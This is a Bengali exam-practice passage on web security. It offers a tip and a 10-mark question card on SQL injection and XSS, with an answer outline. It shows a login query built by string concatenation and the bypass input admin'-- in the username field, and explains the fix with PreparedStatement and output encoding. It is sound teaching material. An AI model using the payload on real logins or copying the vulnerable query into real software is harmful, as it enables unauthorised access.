+এই কোর্সের সবচেয়ে বেশি নম্বর দেওয়া টপিকগুলোর একটা — সরাসরি SQL Injection বা XSS নাম নিয়ে একটা বড় প্রশ্ন আশা করো, প্রায়ই একটা Vulnerable Snippet আর তার সমাধান চাওয়া হয়। `PreparedStatement`-এ পুনর্লিখনের প্যাটার্নটা হুবহু মুখস্থ রাখো আর *কেন* এটা কাজ করে তা ব্যাখ্যা করতে প্রস্তুত থাকো, শুধু মুখস্থ বলে দেওয়া না। এই বিষয়ের কোনো Official Past Paper এখনো স্থানীয়ভাবে পাওয়া যায়নি, তাই নিচের প্রশ্নটাকে একটা Transcribed পরীক্ষার প্রশ্ন হিসেবে নয়, বরং কী ধরনের প্রশ্ন আসতে পারে তার একটা Practice নির্দেশনা হিসেবে ধরো।
+</ExamTip>
+
+<QuestionCard provenance="practice" marks={10} source="Practice question in the style of NU web-engineering papers">
+একটা Login Page তার Query বানায় এভাবে: `"SELECT * FROM users WHERE username='" + user + "' AND password='" + pass + "'"`। (a) একজন User যদি username হিসেবে `admin'--` দেন, তাহলে কী ঘটে তা ব্যাখ্যা করো। (b) একটা PreparedStatement ব্যবহার করে কোডটা নিরাপদভাবে নতুন করে লেখো। (c) SQL Injection ছাড়া আর একটা Application-Level Vulnerability-র নাম দিয়ে সংক্ষেপে বর্ণনা করো।
+
+**উত্তরের রূপরেখা:** (a) `--` বাকি Query-কে Comment করে দেয়, তাই WHERE Clause কার্যত `username='admin'`-এ পরিণত হয়, কোনো Password Check ছাড়াই Attacker Login হয়ে যান। (b) `connection.prepareStatement("SELECT * FROM users WHERE username = ? AND password = ?")` ব্যবহার করো, তারপর `executeQuery()`-এর আগে `setString(1, user)` আর `setString(2, pass)`। (c) XSS — HTML-এ Render হওয়া Unescaped Input একজন Attacker-কে অন্য একজন User-এর Browser-এ Script চালাতে দেয়; `htmlspecialchars()`-এর মতো Output Encoding দিয়ে সমাধান হয়।
+</QuestionCard>
